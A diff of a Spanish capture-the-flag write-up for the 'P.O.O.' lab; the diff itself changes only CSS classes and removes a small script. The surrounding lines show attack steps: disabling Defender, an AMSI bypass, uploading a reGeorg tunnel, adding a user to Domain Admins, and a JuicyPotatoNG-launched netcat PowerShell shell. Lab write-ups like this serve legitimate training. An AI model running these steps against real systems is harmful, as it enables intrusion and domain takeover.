@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -820,13 +819,13 @@ PS C:\Users\Administrator\Documents></span>
 <h4 class="post-title">POO{1196ef8bc523f084ad1732a38a0851d6}</h4><br>
 
 <p class="plain-text">Podemos crear un <code class="language-plaintext highlighter-rouge">proxy</code> mediante la web usando <a href="https://github.com/sensepost/reGeorg">reGeorg</a>, pero antes de esto deshabilitaremos la busqueda de <code class="language-plaintext highlighter-rouge">virus</code> para evitar problemas con el <code class="language-plaintext highlighter-rouge">script</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Set-MpPreference </span><span class="c1">-DisableRealtimeMonitoring </span><span class="ve">$true  </span><span class="p">
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora subimos el <code class="language-plaintext highlighter-rouge">tunnel.aspx</code> en el directorio <code class="language-plaintext highlighter-rouge">wwwroot</code> donde esta montada la web</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\wwwroot> </span><span class="am">upload </span><span class="p">tunnel.aspx
 </span><span class="az">
 Info: Uploading tunnel.aspx to C:\inetpub\wwwroot\tunnel.aspx  
@@ -839,7 +838,7 @@ PS C:\inetpub\wwwroot></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Por defecto la web no ejecuta <code class="language-plaintext highlighter-rouge">aspx</code> pero podemos instalar la extension facilmente</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\wwwroot> </span><span class="am">dism </span><span class="p">/online /enable-feature /all /featurename:IIS-ASPNET45  
 
 Deployment Image Servicing and Management tool
@@ -878,7 +877,7 @@ PS C:\inetpub\wwwroot></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Desde la máquina podemos hacer un <code class="language-plaintext highlighter-rouge">ping</code> al DC para poder ver su dirección <code class="language-plaintext highlighter-rouge">Ipv4</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">ping </span><span class="p">dc
 
 Pinging DC.intranet.poo [172.20.128.53] with 32 bytes of data:  
@@ -1013,7 +1012,7 @@ Session completed.</span>
 <a href="/endgames/poo/4.png" target="_blank"><div><p><img src="/endgames/poo/4.png"></p></div></a>   
 
 <p class="plain-text">Iniciamos por subir el <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView.ps1</a> con <code class="language-plaintext highlighter-rouge">upload</code> e importarlo, sin embargo al hacerlo nos dice que ha sido <code class="language-plaintext highlighter-rouge">bloqueado</code> por el <code class="language-plaintext highlighter-rouge">antivirus</code> por contenido malicioso</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">upload </span><span class="p">PowerView.ps1
 </span><span class="az">
 Info: Uploading PowerView.ps1 to C:\Users\Administrator\Documents\PowerView.ps1
@@ -1036,7 +1035,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos usar la función <code class="language-plaintext highlighter-rouge">Bypass-4MSI</code> incluida en <code class="language-plaintext highlighter-rouge">evil-winrm</code> y ahora al importar el <code class="language-plaintext highlighter-rouge">modulo</code> lo hace sin problemas y no tenemos problemas con el <code class="language-plaintext highlighter-rouge">antivirus</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Bypass-4MSI
 </span><span class="az">
 Info: Patching 4MSI, please be patient...
@@ -1048,27 +1047,27 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Siguiendo las instrucciones en <code class="language-plaintext highlighter-rouge">bloodhound</code> iniciamos definiendo las <code class="language-plaintext highlighter-rouge">credenciales</code> del usuario <code class="language-plaintext highlighter-rouge">p00_adm</code> que hemos conseguido a traves del <code class="language-plaintext highlighter-rouge">kerberoasting</code> attack</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'ZQ!5t4r' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\Administrator\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'intranet.poo\p00_adm'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora añadimos al usuario <code class="language-plaintext highlighter-rouge">p00_adm</code> a <code class="language-plaintext highlighter-rouge">Domain Admins</code> aprovechando el privilegio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Add-DomainGroupMember </span><span class="c1">-Identity </span><span class="az">'Domain Admins' </span><span class="c1">-Members </span><span class="az">'p00_adm' </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="p">  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Con la <code class="language-plaintext highlighter-rouge">credencial</code> de p00_adm que tenemos definida deberiamos de poder invocar un <code class="language-plaintext highlighter-rouge">comando</code> indicando como objetivo el <code class="language-plaintext highlighter-rouge">DC</code>, este se ejecuta como <code class="language-plaintext highlighter-rouge">p00_adm</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">dc </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command </span><span class="p">{ </span><span class="am">whoami</span><span class="p"> }  
 poo\p00_adm
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora simplente buscamos de manera recursiva la <code class="language-plaintext highlighter-rouge">flag</code> que esta en el escritorio del usuario <code class="language-plaintext highlighter-rouge">mr3ks</code> y la leemos, aunque aun no conseguimos una shell interactiva</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">dc </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command </span><span class="p">{ </span><span class="am">dir </span><span class="p">C:\Users </span><span class="c1">-recurse </span><span class="p">flag.txt }
 
     Directory: C:\Users\mr3ks\Desktop
@@ -1246,7 +1245,7 @@ PS C:\Windows\System32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La shell de mssql como cuenta de servicio tiene habilitado <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> el cual nos sirve para suplantar a cualquier usuario incluido <code class="language-plaintext highlighter-rouge">nt authority\system</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Windows\System32> </span><span class="am">whoami</span><span class="p">
 nt service\mssql$poo_public
 PS C:\Windows\System32> </span><span class="am">whoami </span><span class="p">/priv
@@ -1267,7 +1266,7 @@ PS C:\Windows\System32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Y aunque realmente no nos aporta nada ya que somos <code class="language-plaintext highlighter-rouge">Administrator</code> podemos usar <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG</a> para ejecutar <code class="language-plaintext highlighter-rouge">netcat.exe</code> para dejar un listener en el puerto <code class="language-plaintext highlighter-rouge">4444</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t </span><span class="p">*</span><span class="c1"> -p </span><span class="p">C:\ProgramData\netcat.exe </span><span class="c1">-a</span><span class="az"> '-e powershell -lvnp 4444'  
 </span><span class="p">
          JuicyPotatoNG
